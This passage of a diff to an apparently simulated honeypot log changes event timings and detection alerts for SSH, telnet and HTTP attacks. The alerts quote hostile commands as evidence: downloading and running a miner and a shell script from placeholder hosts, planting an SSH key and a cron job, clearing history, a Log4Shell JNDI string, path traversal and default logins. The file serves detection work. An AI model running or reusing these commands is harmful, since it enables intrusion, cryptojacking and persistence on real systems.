    "i": 155,
-   "t": 28.956,
+   "t": 29.337,
    "ip": "172.30.0.27",
    "proto": "http",
    "event": "http_request",
@@ -1283,28 +1283,21 @@
   },
   {
    "i": 156,
-   "t": 29.186,
+   "t": 29.596,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "connect"
   },
   {
    "i": 157,
-   "t": 29.198,
-   "ip": "172.30.0.28",
-   "proto": "ssh",
-   "event": "disconnect"
-  },
-  {
-   "i": 158,
-   "t": 29.236,
+   "t": 29.601,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "client_version"
   },
   {
-   "i": 159,
-   "t": 29.278,
+   "i": 158,
+   "t": 29.601,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "login_failed",
@@ -1312,8 +1305,15 @@
    "password": "tamarugal"
   },
   {
+   "i": 159,
+   "t": 29.609,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
    "i": 160,
-   "t": 34.294,
+   "t": 34.617,
    "ip": "172.30.0.28",
    "proto": "ssh",
    "event": "disconnect"
@@ -1330,7 +1330,7 @@
    "tactics": [
     "credential-access"
    ],
-   "ts": "2026-12-15T03:03:17.370Z",
+   "ts": "2026-12-15T03:07:17.445Z",
    "src_ip": "172.30.0.21",
    "proto": "ssh",
    "events": [
@@ -1346,9 +1346,9 @@
     21
    ],
    "amount": 10,
-   "first_ts": "2026-12-15T03:03:15.000Z",
+   "first_ts": "2026-12-15T03:07:15.117Z",
    "evidence": "10 refused logins within 60 s",
-   "t": 5.991
+   "t": 6.663
   },
   {
    "rule": "hp_ssh_bruteforce",
@@ -1360,7 +1360,7 @@
    "tactics": [
     "credential-access"
    ],
-   "ts": "2026-12-15T03:03:19.988Z",
+   "ts": "2026-12-15T03:07:20.105Z",
    "src_ip": "172.30.0.21",
    "proto": "ssh",
    "events": [
@@ -1370,15 +1370,15 @@
     28,
     31,
     33,
-    37,
-    40,
+    34,
+    41,
     46,
     51
    ],
    "amount": 10,
-   "first_ts": "2026-12-15T03:03:17.621Z",
+   "first_ts": "2026-12-15T03:07:17.697Z",
    "evidence": "10 refused logins within 60 s",
-   "t": 8.609
+   "t": 9.323
   },
   {
    "rule": "hp_credential_stuffing",
@@ -1390,23 +1390,23 @@
    "tactics": [
     "credential-access"
    ],
-   "ts": "2026-12-15T03:03:22.177Z",
+   "ts": "2026-12-15T03:07:22.168Z",
    "src_ip": "172.30.0.22",
    "proto": "ssh",
    "events": [
-    36,
+    37,
     45,
     50,
-    59,
-    67,
-    75,
+    62,
+    68,
+    76,
     82,
     90
    ],
    "amount": 8,
-   "first_ts": "2026-12-15T03:03:19.160Z",
+   "first_ts": "2026-12-15T03:07:19.279Z",
    "evidence": "8 different username values within 120 s",
-   "t": 10.798
+   "t": 11.386
   },
   {
    "rule": "hp_default_account_login",
@@ -1419,14 +1419,14 @@
     "initial-access",
     "persistence"
    ],
-   "ts": "2026-12-15T03:03:22.570Z",
+   "ts": "2026-12-15T03:07:22.779Z",
    "src_ip": "172.30.0.23",
    "proto": "ssh",
    "events": [
-    95
+    99
    ],
    "evidence": "ssh login root:123456",
-   "t": 11.191
+   "t": 11.997
   },
   {
    "rule": "hp_discovery_commands",
@@ -1438,14 +1438,14 @@
    "tactics": [
     "discovery"
    ],
-   "ts": "2026-12-15T03:03:22.618Z",
+   "ts": "2026-12-15T03:07:22.826Z",
    "src_ip": "172.30.0.23",
    "proto": "ssh",
    "events": [
     100
    ],
    "evidence": "uname -a",
-   "t": 11.239
+   "t": 12.044
   },
   {
    "rule": "hp_discovery_commands",
@@ -1457,14 +1457,14 @@
    "tactics": [
     "discovery"
    ],
-   "ts": "2026-12-15T03:03:23.063Z",
+   "ts": "2026-12-15T03:07:23.271Z",
    "src_ip": "172.30.0.23",
    "proto": "ssh",
    "events": [
     102
    ],
    "evidence": "cat /proc/cpuinfo | grep name | wc -l",
-   "t": 11.684
+   "t": 12.489
   },
   {
    "rule": "hp_cryptominer",
@@ -1476,14 +1476,14 @@
    "tactics": [
     "impact"
    ],
-   "ts": "2026-12-15T03:03:23.869Z",
+   "ts": "2026-12-15T03:07:24.077Z",
    "src_ip": "172.30.0.23",
    "proto": "ssh",
    "events": [
-    104
+    105
    ],
    "evidence": "wget http://203.0.113.50/xmrig -O /tmp/.kswapd",
-   "t": 12.49
+   "t": 13.295
   },
   {
    "rule": "hp_ingress_tool_transfer",
@@ -1495,14 +1495,14 @@
    "tactics": [
     "command-and-control"
    ],
-   "ts": "2026-12-15T03:03:23.869Z",
+   "ts": "2026-12-15T03:07:24.077Z",
    "src_ip": "172.30.0.23",
    "proto": "ssh",
    "events": [
-    104
+    105
    ],
    "evidence": "wget http://203.0.113.50/xmrig -O /tmp/.kswapd",
-   "t": 12.49
+   "t": 13.295
   },
   {
    "rule": "hp_chmod_executable",
@@ -1514,14 +1514,14 @@
    "tactics": [
     "defense-evasion"
    ],
-   "ts": "2026-12-15T03:03:24.273Z",
+   "ts": "2026-12-15T03:07:24.482Z",
    "src_ip": "172.30.0.23",
    "proto": "ssh",
    "events": [
-    105
+    106
    ],
    "evidence": "chmod +x /tmp/.kswapd",
-   "t": 12.894
+   "t": 13.7
   },
   {
    "rule": "hp_cryptominer",
@@ -1533,14 +1533,14 @@
    "tactics": [
     "impact"
    ],
-   "ts": "2026-12-15T03:03:24.676Z",
+   "ts": "2026-12-15T03:07:24.886Z",
    "src_ip": "172.30.0.23",
    "proto": "ssh",
    "events": [
     107
    ],
    "evidence": "nohup /tmp/.kswapd -o stratum+tcp://pool.example.net:3333 -u wallet1 &",
-   "t": 13.297
+   "t": 14.104
   },
   {
    "rule": "hp_default_account_login",
@@ -1553,14 +1553,14 @@
     "initial-access",
     "persistence"
    ],
-   "ts": "2026-12-15T03:03:28.581Z",
+   "ts": "2026-12-15T03:07:27.714Z",
    "src_ip": "172.30.0.24",
    "proto": "ssh",
    "events": [
     118
    ],
    "evidence": "ssh login pi:raspberry",
-   "t": 17.202
+   "t": 16.932
   },
   {
    "rule": "hp_ssh_authorized_keys",
@@ -1572,14 +1572,14 @@
    "tactics": [
     "persistence"
    ],
-   "ts": "2026-12-15T03:03:29.077Z",
+   "ts": "2026-12-15T03:07:28.204Z",
    "src_ip": "172.30.0.24",
    "proto": "ssh",
    "events": [
     120
    ],
    "evidence": "echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCexampleonlynotarealkey simulated\" >> ~/.ssh/authorized_keys",
-   "t": 17.698
+   "t": 17.422
   },
   {
    "rule": "hp_cron_persistence",
@@ -1592,14 +1592,14 @@
     "persistence",
     "execution"
    ],
-   "ts": "2026-12-15T03:03:29.486Z",
+   "ts": "2026-12-15T03:07:28.612Z",
    "src_ip": "172.30.0.24",
    "proto": "ssh",
    "events": [
     121
    ],
    "evidence": "(crontab -l 2>/dev/null; echo \"*/5 * * * * /tmp/.x\") | crontab -",
-   "t": 18.107
+   "t": 17.83
   },
   {
    "rule": "hp_history_cleared",
@@ -1611,14 +1611,14 @@
    "tactics": [
     "defense-evasion"
    ],
-   "ts": "2026-12-15T03:03:29.891Z",
+   "ts": "2026-12-15T03:07:29.018Z",
    "src_ip": "172.30.0.24",
    "proto": "ssh",
    "events": [
     122
    ],
    "evidence": "unset HISTFILE; history -c",
-   "t": 18.512
+   "t": 18.236
   },
   {
    "rule": "hp_default_account_login",
@@ -1631,14 +1631,14 @@
     "initial-access",
     "persistence"
    ],
-   "ts": "2026-12-15T03:03:33.234Z",
+   "ts": "2026-12-15T03:07:32.966Z",
    "src_ip": "172.30.0.25",
    "proto": "telnet",
    "events": [
     132
    ],
    "evidence": "telnet login admin:admin",
-   "t": 21.855
+   "t": 22.184
   },
   {
    "rule": "hp_busybox_probe",
@@ -1650,14 +1650,14 @@
    "tactics": [
     "discovery"
    ],
-   "ts": "2026-12-15T03:03:34.838Z",
+   "ts": "2026-12-15T03:07:34.571Z",
    "src_ip": "172.30.0.25",
    "proto": "telnet",
    "events": [
     137
    ],
    "evidence": "/bin/busybox HCHILE",
-   "t": 23.459
+   "t": 23.789
   },
   {
    "rule": "hp_chmod_executable",
@@ -1669,14 +1669,14 @@
    "tactics": [
     "defense-evasion"
    ],
-   "ts": "2026-12-15T03:03:35.239Z",
+   "ts": "2026-12-15T03:07:34.972Z",
    "src_ip": "172.30.0.25",
    "proto": "telnet",
    "events": [
     138
    ],
    "evidence": "cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh",
-   "t": 23.86
+   "t": 24.19
   },
   {
    "rule": "hp_ingress_tool_transfer",
@@ -1688,14 +1688,14 @@
    "tactics": [
     "command-and-control"
    ],
-   "ts": "2026-12-15T03:03:35.239Z",
+   "ts": "2026-12-15T03:07:34.972Z",
    "src_ip": "172.30.0.25",
    "proto": "telnet",
    "events": [
     138
    ],
    "evidence": "cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh",
-   "t": 23.86
+   "t": 24.19
   },
   {
    "rule": "hp_shell_script_run",
@@ -1707,14 +1707,14 @@
    "tactics": [
     "execution"
    ],
-   "ts": "2026-12-15T03:03:35.239Z",
+   "ts": "2026-12-15T03:07:34.972Z",
    "src_ip": "172.30.0.25",
    "proto": "telnet",
    "events": [
     138
    ],
    "evidence": "cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh",
-   "t": 23.86
+   "t": 24.19
   },
   {
    "rule": "hp_secrets_file_probe",
@@ -1726,14 +1726,14 @@
    "tactics": [
     "credential-access"
    ],
-   "ts": "2026-12-15T03:03:36.725Z",
+   "ts": "2026-12-15T03:07:35.399Z",
    "src_ip": "172.30.0.26",
    "proto": "http",
    "events": [
     146
    ],
    "evidence": "GET /.env  UA: Mozilla/5.0 zgrab/0.x",
-   "t": 25.346
+   "t": 24.617
   },
   {
    "rule": "hp_secrets_file_probe",
@@ -1745,14 +1745,14 @@
    "tactics": [
     "credential-access"
    ],
-   "ts": "2026-12-15T03:03:37.632Z",
+   "ts": "2026-12-15T03:07:36.305Z",
    "src_ip": "172.30.0.26",
    "proto": "http",
    "events": [
     149
    ],
    "evidence": "GET /.git/config  UA: Mozilla/5.0 zgrab/0.x",
-   "t": 26.253
+   "t": 25.523
   },
   {
    "rule": "hp_web_vuln_scan",
@@ -1764,7 +1764,7 @@
    "tactics": [
     "reconnaissance"
    ],
-   "ts": "2026-12-15T03:03:37.934Z",
+   "ts": "2026-12-15T03:07:36.608Z",
    "src_ip": "172.30.0.26",
    "proto": "http",
    "events": [
@@ -1775,9 +1775,9 @@
     150
    ],
    "amount": 5,
-   "first_ts": "2026-12-15T03:03:36.725Z",
+   "first_ts": "2026-12-15T03:07:35.399Z",
    "evidence": "5 different path values within 60 s",
-   "t": 26.555
+   "t": 25.826
   },
   {
    "rule": "hp_log4shell_string",
@@ -1789,14 +1789,14 @@
    "tactics": [
     "initial-access"
    ],
-   "ts": "2026-12-15T03:03:39.722Z",
+   "ts": "2026-12-15T03:07:39.506Z",
    "src_ip": "172.30.0.27",
    "proto": "http",
    "events": [
     153
    ],
    "evidence": "GET /  UA: ${jndi:ldap://203.0.113.9:1389/Exploit}",
-   "t": 28.343
+   "t": 28.724
   },
   {
    "rule": "hp_path_traversal",
@@ -1808,14 +1808,14 @@
    "tactics": [
     "initial-access"
    ],
-   "ts": "2026-12-15T03:03:40.032Z",
+   "ts": "2026-12-15T03:07:39.817Z",
    "src_ip": "172.30.0.27",
    "proto": "http",
    "events": [
     154
    ],
    "evidence": "GET /cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd  UA: curl/8.5.0",
-   "t": 28.653
+   "t": 29.035
   }
  ],
  "places": {
